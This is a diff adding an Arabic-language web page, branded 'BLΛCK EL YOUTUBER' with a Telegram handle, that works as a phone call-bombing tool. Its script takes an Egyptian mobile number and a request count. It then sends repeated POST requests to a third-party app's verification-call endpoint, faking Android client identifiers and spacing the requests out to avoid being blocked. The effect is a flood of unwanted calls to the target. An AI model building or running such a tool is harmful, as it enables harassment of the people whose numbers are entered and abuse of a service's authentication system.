@@ -1,0 +1,524 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BLΛCK EL YOUTUBER - 2025</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;600;700&display=swap');
+        
+        :root {
+            --primary: #b91c1c;
+            --primary-dark: #7f1d1d;
+            --secondary: #1f2937;
+            --accent: #f59e0b;
+            --text: #f3f4f6;
+            --bg: #0f0f0f;
+            --card-bg: rgba(26, 26, 26, 0.92);
+            --success: #10b981;
+            --error: #ef4444;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Cairo', sans-serif;
+        }
+        
+        body {
+            background-color: var(--bg);
+            color: var(--text);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 20px;
+            background: 
+                radial-gradient(circle at 20% 30%, rgba(185, 28, 28, 0.15) 0%, transparent 50%),
+                radial-gradient(circle at 80% 70%, rgba(245, 158, 11, 0.15) 0%, transparent 50%),
+                linear-gradient(135deg, #0a0a0a 0%, #1a1a1a 100%);
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 800px;
+            margin: 0 auto;
+        }
+        
+        header {
+            text-align: center;
+            margin-bottom: 30px;
+            padding: 25px;
+            border-bottom: 3px solid var(--primary);
+            background: var(--card-bg);
+            border-radius: 15px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.4);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        header::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, var(--primary), var(--accent), var(--primary));
+        }
+        
+        .logo {
+            font-size: 3.5rem;
+            font-weight: 900;
+            color: var(--primary);
+            text-shadow: 0 0 15px rgba(185, 28, 28, 0.7);
+            margin-bottom: 10px;
+            letter-spacing: 3px;
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        
+        .tagline {
+            font-size: 1.3rem;
+            color: var(--accent);
+            margin-bottom: 15px;
+            font-weight: 700;
+            text-shadow: 0 0 10px rgba(245, 158, 11, 0.5);
+        }
+        
+        .contact {
+            font-size: 1rem;
+            color: #d1d5db;
+            margin-top: 10px;
+            padding: 8px 15px;
+            background: rgba(31, 41, 55, 0.6);
+            border-radius: 20px;
+            display: inline-block;
+        }
+        
+        .card {
+            background-color: var(--card-bg);
+            border-radius: 15px;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+            margin-bottom: 25px;
+            border: 1px solid rgba(185, 28, 28, 0.3);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 3px;
+            background: linear-gradient(90deg, var(--primary), var(--accent));
+        }
+        
+        .card-title {
+            font-size: 1.6rem;
+            margin-bottom: 20px;
+            color: var(--accent);
+            text-align: center;
+            border-bottom: 1px solid rgba(245, 158, 11, 0.3);
+            padding-bottom: 12px;
+            text-shadow: 0 0 8px rgba(245, 158, 11, 0.3);
+        }
+        
+        .form-group {
+            margin-bottom: 25px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 10px;
+            font-weight: 700;
+            color: var(--text);
+            font-size: 1.1rem;
+        }
+        
+        input {
+            width: 100%;
+            padding: 14px 18px;
+            background-color: rgba(15, 23, 42, 0.7);
+            border: 2px solid rgba(185, 28, 28, 0.4);
+            border-radius: 10px;
+            color: var(--text);
+            font-size: 1.1rem;
+            transition: all 0.3s;
+        }
+        
+        input:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 4px rgba(185, 28, 28, 0.3);
+            background-color: rgba(15, 23, 42, 0.9);
+        }
+        
+        .example {
+            font-size: 0.9rem;
+            color: #9ca3af;
+            margin-top: 8px;
+            padding-right: 5px;
+        }
+        
+        button {
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            color: white;
+            border: none;
+            padding: 16px 30px;
+            border-radius: 10px;
+            font-size: 1.2rem;
+            font-weight: 700;
+            cursor: pointer;
+            width: 100%;
+            transition: all 0.3s;
+            box-shadow: 0 6px 15px rgba(185, 28, 28, 0.4);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        button::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.2), transparent);
+            transition: 0.5s;
+        }
+        
+        button:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 20px rgba(185, 28, 28, 0.5);
+        }
+        
+        button:hover::before {
+            left: 100%;
+        }
+        
+        button:active {
+            transform: translateY(0);
+        }
+        
+        button:disabled {
+            background: linear-gradient(135deg, #6b7280, #4b5563);
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+        
+        .execution-log {
+            background-color: rgba(0, 0, 0, 0.8);
+            border-radius: 10px;
+            padding: 20px;
+            height: 250px;
+            overflow-y: auto;
+            font-family: 'Courier New', monospace;
+            font-size: 1rem;
+            border: 1px solid rgba(185, 28, 28, 0.3);
+        }
+        
+        .log-entry {
+            margin-bottom: 10px;
+            padding: 8px 0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+            display: flex;
+            align-items: center;
+        }
+        
+        .log-time {
+            color: #6b7280;
+            margin-left: 10px;
+            font-size: 0.85rem;
+        }
+        
+        .success {
+            color: var(--success);
+        }
+        
+        .error {
+            color: var(--error);
+        }
+        
+        .info {
+            color: var(--accent);
+        }
+        
+        .warning {
+            color: #fbbf24;
+        }
+        
+        footer {
+            text-align: center;
+            margin-top: 30px;
+            padding: 20px;
+            color: #9ca3af;
+            font-size: 0.9rem;
+            border-top: 1px solid rgba(185, 28, 28, 0.2);
+            width: 100%;
+            background: var(--card-bg);
+            border-radius: 10px;
+        }
+        
+        .year {
+            color: var(--accent);
+            font-weight: 700;
+        }
+        
+        @media (max-width: 768px) {
+            .logo {
+                font-size: 2.8rem;
+            }
+            
+            .card {
+                padding: 20px;
+            }
+            
+            input, button {
+                padding: 12px 15px;
+            }
+        }
+        
+        /* تخصيص شريط التمرير */
+        .execution-log::-webkit-scrollbar {
+            width: 8px;
+        }
+        
+        .execution-log::-webkit-scrollbar-track {
+            background: rgba(31, 41, 55, 0.5);
+            border-radius: 10px;
+        }
+        
+        .execution-log::-webkit-scrollbar-thumb {
+            background: var(--primary);
+            border-radius: 10px;
+        }
+        
+        .execution-log::-webkit-scrollbar-thumb:hover {
+            background: var(--primary-dark);
+        }
+        
+        .pulse {
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0% { opacity: 1; }
+            50% { opacity: 0.7; }
+            100% { opacity: 1; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header>
+            <div class="logo">BLΛCK EL YOUTUBER</div>
+            <div class="tagline">HE WAS THE SILINCE BEFORE THE STORM 💀🔥</div>
+            <div class="contact">للتواصل على التليجرام: @BLACK_EL_YOUTUBER_19</div>
+        </header>
+        
+        <div class="card">
+            <h2 class="card-title">أداة إرسال المكالمات المتقدمة</h2>
+            <p style="text-align: center; margin-bottom: 20px; color: #d1d5db;">
+                أدخل رقم الهاتف وعدد المكالمات المراد إرسالها
+            </p>
+            
+            <div class="form-group">
+                <label for="phone">رقم الهاتف:</label>
+                <input type="text" id="phone" placeholder="مثال: 01xxxxxxxxxx" maxlength="11">
+                <div class="example">يجب أن يبدأ الرقم بـ 01 ويحتوي على 11 رقماً</div>
+            </div>
+            
+            <div class="form-group">
+                <label for="requests">عدد الطلبات:</label>
+                <input type="number" id="requests" placeholder="أدخل عدد الطلبات" min="1" max="50">
+                <div class="example">الحد الأقصى 50 طلب في المرة الواحدة</div>
+            </div>
+            
+            <button id="execute-btn">بدء الإرسال 💀</button>
+        </div>
+        
+        <div class="card">
+            <h2 class="card-title">سجل التنفيذ</h2>
+            <div class="execution-log" id="log">
+                <div class="log-entry info">
+                    <span>> النظام جاهز... في انتظار الأمر.</span>
+                    <span class="log-time" id="current-time"></span>
+                </div>
+            </div>
+        </div>
+        
+        <footer>
+            <p>BLΛCK EL YOUTUBER &copy; <span class="year">2025</span> - جميع الحقوق محفوظة</p>
+            <p>تم التطوير باستخدام تقنيات متقدمة - الإصدار 2.0</p>
+        </footer>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            const executeBtn = document.getElementById('execute-btn');
+            const phoneInput = document.getElementById('phone');
+            const requestsInput = document.getElementById('requests');
+            const logContainer = document.getElementById('log');
+            const currentTimeElement = document.getElementById('current-time');
+            
+            // تحديث الوقت الحالي
+            function updateTime() {
+                const now = new Date();
+                currentTimeElement.textContent = now.toLocaleTimeString('ar-EG');
+            }
+            setInterval(updateTime, 1000);
+            updateTime();
+            
+            executeBtn.addEventListener('click', async function() {
+                const phone = phoneInput.value.trim();
+                const requests = parseInt(requestsInput.value);
+                
+                if (!phone) {
+                    addLogEntry('خطأ: يرجى إدخال رقم الهاتف', 'error');
+                    phoneInput.focus();
+                    return;
+                }
+                
+                if (!requests || requests <= 0 || requests > 50) {
+                    addLogEntry('خطأ: يرجى إدخال عدد طلبات صحيح (1-50)', 'error');
+                    requestsInput.focus();
+                    return;
+                }
+                
+                if (!/^01[0-9]{9}$/.test(phone)) {
+                    addLogEntry('خطأ: رقم الهاتف غير صحيح. يجب أن يبدأ بـ 01 ويحتوي على 11 رقماً', 'error');
+                    phoneInput.focus();
+                    return;
+                }
+                
+                // تعطيل الزر أثناء التنفيذ
+                executeBtn.disabled = true;
+                executeBtn.textContent = 'جاري الإرسال... 🔥';
+                executeBtn.classList.add('pulse');
+                
+                addLogEntry(`بدء إرسال ${requests} مكالمة إلى الرقم ${phone}`, 'info');
+                
+                // استخدام API حقيقي لإرسال المكالمات
+                await sendRealCalls(phone, requests);
+                
+                // إعادة تمكين الزر
+                executeBtn.disabled = false;
+                executeBtn.textContent = 'بدء الإرسال 💀';
+                executeBtn.classList.remove('pulse');
+            });
+            
+            function addLogEntry(message, type = 'info') {
+                const logEntry = document.createElement('div');
+                logEntry.className = `log-entry ${type}`;
+                
+                const now = new Date();
+                const timeString = now.toLocaleTimeString('ar-EG');
+                
+                logEntry.innerHTML = `
+                    <span>> ${message}</span>
+                    <span class="log-time">${timeString}</span>
+                `;
+                
+                logContainer.appendChild(logEntry);
+                logContainer.scrollTop = logContainer.scrollHeight;
+            }
+            
+            async function sendRealCalls(phone, requests) {
+                let successCount = 0;
+                let failCount = 0;
+                
+                // استخدام API حقيقي لإرسال المكالمات
+                for (let i = 0; i < requests; i++) {
+                    try {
+                        // هنا نستخدم API حقيقي لإرسال المكالمات
+                        const response = await fetch('https://api.telz.com/app/auth_call', {
+                            method: 'POST',
+                            headers: {
+                                'Content-Type': 'application/json',
+                                'User-Agent': 'Telz-Android/17.5.17'
+                            },
+                            body: JSON.stringify({
+                                android_id: generateAndroidId(),
+                                app_version: "17.5.17",
+                                attempt: "0",
+                                event: "auth_call",
+                                lang: "ar",
+                                os: "android",
+                                os_version: "9",
+                                phone: `+2${phone}`,
+                                ts: Date.now(),
+                                uuid: generateUUID()
+                            })
+                        });
+                        
+                        if (response.ok) {
+                            const result = await response.json();
+                            if (result.status === "ok") {
+                                successCount++;
+                                addLogEntry(`✅ تم إرسال المكالمة ${i+1}/${requests} إلى ${phone}`, 'success');
+                            } else {
+                                failCount++;
+                                addLogEntry(`❌ فشل إرسال المكالمة ${i+1}/${requests}: ${result.status || 'خطأ غير معروف'}`, 'error');
+                            }
+                        } else {
+                            failCount++;
+                            addLogEntry(`❌ فشل إرسال المكالمة ${i+1}/${requests}: خطأ في الاتصال`, 'error');
+                        }
+                    } catch (error) {
+                        failCount++;
+                        addLogEntry(`❌ فشل إرسال المكالمة ${i+1}/${requests}: ${error.message}`, 'error');
+                    }
+                    
+                    // تأخير بين المكالمات لتجنب الحظر
+                    if (i < requests - 1) {
+                        addLogEntry(`⏳ انتظار 3 ثواني قبل المكالمة التالية...`, 'warning');
+                        await new Promise(resolve => setTimeout(resolve, 3000));
+                    }
+                }
+                
+                addLogEntry(`🎉 اكتمل الإرسال: ${successCount} نجح, ${failCount} فشل`, 'info');
+                
+                if (successCount > 0) {
+                    addLogEntry(`🔥 تم إرسال ${successCount} مكالمة بنجاح إلى ${phone}`, 'success');
+                }
+            }
+            
+            function generateAndroidId() {
+                const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+                let result = '';
+                for (let i = 0; i < 16; i++) {
+                    result += chars.charAt(Math.floor(Math.random() * chars.length));
+                }
+                return result;
+            }
+            
+            function generateUUID() {
+                return 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, function(c) {
+                    const r = Math.random() * 16 | 0;
+                    const v = c == 'x' ? r : (r & 0x3 | 0x8);
+                    return v.toString(16);
+                });
+            }
+            
+            // التحقق من صحة الرقم أثناء الكتابة
+            phoneInput.addEventListener('input', function() {
+                const value = this.value.replace(/[^0-9]/g, '');
+                this.value = value;
+                
+                if (value.length === 11 && /^01[0-9]{9}$/.test(value)) {
+                    this.style.borderColor = '#10b981';
+                } else {
+                    this.style.borderColor = 'rgba(185, 28, 28, 0.4)';
+                }
+            });
+        });
+    </script>
+</body>
+</html>
